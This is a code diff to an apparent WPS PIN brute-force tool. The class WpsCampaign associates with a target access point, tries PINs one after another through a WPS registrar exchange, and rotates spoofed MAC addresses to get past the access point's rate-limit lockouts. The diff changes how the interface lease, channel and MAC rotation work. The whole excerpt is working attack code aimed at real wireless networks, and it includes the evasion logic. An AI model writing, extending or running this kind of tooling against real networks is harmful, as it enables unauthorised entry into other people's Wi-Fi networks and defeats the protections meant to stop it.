@@ -150,7 +150,6 @@ class WpsCampaign(Campaign):
 
     button_id = "btn-wps-pin"
     key = "wps"
-    hotkey = ("i", "WPS PIN")
     idle_label = "WPS PIN"
     run_label = "Stop PIN"
     idle_variant = "primary"
@@ -184,7 +183,6 @@ class WpsCampaign(Campaign):
         super().__init__(ap=target, array=array)
         self.target = target
         self.bssid = target.bssid.lower()
-        self.channel = target.channel
         self.state_dir = Config.captures_dir
         self.log = log or logger.info
         self.attempt_delay = attempt_delay
@@ -313,20 +311,13 @@ class WpsCampaign(Campaign):
     # ---- the sweep ----------------------------------------------------------
     async def _ensure_session(self) -> bool:
         if self.assoc is None:
-            # The lease entered active monitor as our MAC; a _rotate_mac changes it, so enter it again.
-            rotated = (self._lease is not None and self._lease.active_monitor_mac
-                       and str_to_mac(self._lease.active_monitor_mac) != self.our_mac)
-            if rotated:
-                await self._lease.enter_active_monitor(self.our_mac)
-                if self._lease.active_monitor_mac:
-                    self.our_mac = str_to_mac(self._lease.active_monitor_mac)
-            self.assoc = Association(self.iface, self.bssid, self.target.ssid_bytes or b"",
-                                     self.channel, our_mac=self.our_mac,
+            self.assoc = Association(self._lease.iface, self.bssid, self.target.ssid_bytes or b"",
+                                     self.target, our_mac=self.our_mac,
                                      assoc_trailer_ies=wps_assoc_ie(WPS_REQ_REGISTRAR, self.wsc_2_0),
                                      should_stop=lambda: self.stopped,
                                      beacon_frame=self.target.last_beacon_frame)
             self.assoc.start()
-            self.transport = WlanTransport(self.iface, str_to_mac(self.bssid), self.our_mac)
+            self.transport = WlanTransport(self._lease.iface, str_to_mac(self.bssid), self.our_mac)
             self.transport.start()
         if not self.assoc.associated:
             return await self.assoc.associate()
@@ -338,7 +329,7 @@ class WpsCampaign(Campaign):
             return AttemptOutcome(PinResult.PROTO_ERROR, pin, detail="assoc failed")
         self.transport.drain()
         reg = WpsRegistrar(self.transport, str_to_mac(self.bssid), self.our_mac,
-                           channel=self.channel, wsc_2_0=self.wsc_2_0,
+                           channel=self.target.channel, wsc_2_0=self.wsc_2_0,
                            tx_ack=self._tx_ack,
                            ack_resends=self._ack_resends if self._tx_ack else 0,
                            should_stop=lambda: self.stopped)
@@ -476,11 +467,13 @@ class WpsCampaign(Campaign):
 
     async def _loop(self) -> None:
         self.status = "running"
-        self._lease = self.array.lease(channel=self.channel, fake_mac=self.our_mac,
+        self._lease = self.array.lease(channel=self.target.channel, fake_mac=True,
                                        bssid=str_to_mac(self.bssid), ack_tally=self._tx_ack)
         await self._lease.acquire()
-        if self._lease.active_monitor_mac:
-            self.our_mac = str_to_mac(self._lease.active_monitor_mac)
+        warning = self._lease.iface.active_monitor_warning()
+        if warning is not None:
+            self.log(warning)
+        self.our_mac = str_to_mac(self._lease.active_monitor_mac)
         name = self.target.ssid or self.bssid
         logger.info("WPS campaign start on %s (mac %s)", name, self.our_mac.hex())
 
@@ -516,7 +509,7 @@ class WpsCampaign(Campaign):
                         )
                         self._save_state()
                         break
-                    self._rotate_mac()
+                    await self._rotate_mac()
                     continue
 
                 pin = self._next_pin()
@@ -530,7 +523,7 @@ class WpsCampaign(Campaign):
                 prev_phase = self.state.phase
                 t0 = time.monotonic()
                 out = await self._try(pin)
-                if self._tx_ack and not self._ap_ever_acked and self.iface.acks_seen(self.our_mac):
+                if self._tx_ack and not self._ap_ever_acked and self._lease.iface.acks_seen(self.our_mac):
                     self._ap_ever_acked = True
                 # EWMA: Exponentially Weighted Moving Average. tl;dr math
                 self._attempt_ewma = 0.7 * self._attempt_ewma + 0.3 * (time.monotonic() - t0)
@@ -741,12 +734,12 @@ class WpsCampaign(Campaign):
         self.transport = None
         self._last_attempt_sig = None
 
-    def _rotate_mac(self) -> None:
-        """Fresh random MAC (+ fresh session). Rate-limit fallback only. The AP is NOT
+    async def _rotate_mac(self) -> None:
+        """Fresh MAC (+ fresh session). Rate-limit fallback only. The AP is NOT
         one-shot-per-MAC (proven on hardware), so this is not part of the normal loop."""
         self._reset_session()
         old = self.our_mac
-        self.our_mac = random_client_mac()
+        self.our_mac = await self._lease.rotate_mac()
         logger.debug("WPS rotated MAC %s -> %s", old.hex(), self.our_mac.hex())
 
     def _attempt_prefix(self, pin: str) -> str:
